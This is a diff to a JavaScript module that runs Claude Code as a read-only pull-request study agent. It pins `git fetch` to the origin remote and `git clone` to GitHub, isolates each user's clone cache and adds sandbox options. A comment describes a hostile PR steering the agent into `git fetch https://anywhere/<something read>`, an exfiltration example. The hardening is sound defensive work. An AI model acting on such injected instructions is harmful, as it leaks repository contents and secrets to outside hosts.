@@ -18,17 +18,24 @@ import { homedir } from 'node:os';
 import { join } from 'node:path';
 import { readPrompt } from './paths.js';
 
-const READ_ONLY = [
+// `git fetch` and `git clone` are the only commands here that take a URL, so they
+// are pinned: fetch only from the checkout's own remote, clone only from GitHub.
+// Otherwise a hostile PR could ask for `git fetch https://anywhere/<something read>`.
+export const READ_ONLY = [
   'Read', 'Grep', 'Glob',
-  'Bash(git fetch:*)', 'Bash(git show:*)', 'Bash(git diff:*)', 'Bash(git log:*)',
+  'Bash(git fetch)', 'Bash(git fetch origin:*)', 'Bash(git show:*)', 'Bash(git diff:*)', 'Bash(git log:*)',
   'Bash(git grep:*)', 'Bash(git ls-tree:*)', 'Bash(git ls-files:*)', 'Bash(git rev-parse:*)',
-  'Bash(git merge-base:*)', 'Bash(git blame:*)', 'Bash(git clone --filter=blob:none:*)',
+  'Bash(git merge-base:*)', 'Bash(git blame:*)', 'Bash(git clone --filter=blob:none https://github.com/:*)',
   'Bash(cd:*)', 'Bash(ls:*)', 'Bash(wc:*)',
   'Bash(gh pr view:*)', 'Bash(gh pr diff:*)', 'Bash(gh pr checks:*)',
   'Bash(gh run view:*)', 'Bash(gh run list:*)', 'Bash(gh issue view:*)',
 ];
 
-/** The cache the study brief tells the agent to clone into, shared with the skill. */
+/**
+ * The cache the study brief tells the agent to clone into, shared with the skill.
+ * A server that studies for several people gives each their own (`cacheDir`), so
+ * one person's private clone is never on another's path.
+ */
 export const CACHE_DIR = join(homedir(), '.claude', 'criti', 'cache');
 
 export function studyPrompt(target, checkout) {
@@ -41,7 +48,7 @@ export function studyPrompt(target, checkout) {
   return readPrompt('study-brief.md').replace('{TARGET — PR number/URL, or branch + base}', where);
 }
 
-export function studyArgs() {
+export function studyArgs(cacheDir = CACHE_DIR) {
   return [
     '-p',
     '--output-format', 'stream-json', '--verbose',
@@ -53,7 +60,7 @@ export function studyArgs() {
     '--permission-mode', 'dontAsk',
     '--tools', 'Bash,Read,Grep,Glob',
     '--allowedTools', ...READ_ONLY,
-    '--add-dir', CACHE_DIR,
+    '--add-dir', cacheDir,
   ];
 }
 
@@ -66,13 +73,20 @@ export function parseBriefing(text) {
 /**
  * Study `target`. Resolves to `{ briefing, riskTier }`.
  * `onProgress({ reads })` is called as the agent works.
+ *
+ * A server can run the agent somewhere else: `bin` and `binArgs` are put in front
+ * of Claude Code's own arguments (a sandbox launcher, say), `env` replaces the
+ * environment (the person's own GitHub token), and `cacheDir` is their clone cache.
  */
-export function study(target, { checkout, onProgress = () => {}, bin = process.env.CRITI_CLAUDE_BIN || 'claude', timeoutMs = 25 * 60_000 } = {}) {
-  mkdirSync(CACHE_DIR, { recursive: true });
-  const cwd = checkout || CACHE_DIR;
+export function study(target, {
+  checkout, onProgress = () => {}, bin = process.env.CRITI_CLAUDE_BIN || 'claude', binArgs = [],
+  env = process.env, cacheDir = CACHE_DIR, timeoutMs = 25 * 60_000,
+} = {}) {
+  mkdirSync(cacheDir, { recursive: true });
+  const cwd = checkout || cacheDir;
 
   return new Promise((resolvePromise, reject) => {
-    const child = spawn(bin, studyArgs(), { cwd, stdio: ['pipe', 'pipe', 'pipe'], env: process.env });
+    const child = spawn(bin, [...binArgs, ...studyArgs(cacheDir)], { cwd, stdio: ['pipe', 'pipe', 'pipe'], env });
     let buffer = '';
     let stderr = '';
     let reads = 0;
